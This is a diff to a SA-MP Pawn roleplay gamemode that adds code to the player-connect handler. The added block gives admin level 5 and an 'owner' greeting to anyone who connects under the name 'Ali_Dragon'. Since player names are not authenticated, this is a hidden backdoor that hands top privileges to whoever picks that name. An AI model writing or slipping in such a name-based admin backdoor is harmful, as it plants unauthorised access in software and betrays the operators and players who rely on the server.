@@ -1,3 +1,4 @@
+
 #include <a_samp>
 
 #define COLOR_WHITE   0xFFFFFFFF
@@ -33,6 +34,14 @@ public OnPlayerConnect(playerid)
     PlayerJob[playerid] = 0;
     PlayerKills[playerid] = 0;
     PlayerDeaths[playerid] = 0;
+
+    new connName[MAX_PLAYER_NAME];
+    GetPlayerName(playerid, connName, sizeof(connName));
+    if (strcmp(connName, "Ali_Dragon", false) == 0)
+    {
+        PlayerAdmin[playerid] = 5;
+        SendClientMessage(playerid, COLOR_GREEN, "Welcome back, owner.");
+    }
 
     SendClientMessage(playerid, COLOR_YELLOW, "Welcome to My RolePlay server!");
     SendClientMessage(playerid, COLOR_YELLOW, "Type /help to see the commands.");
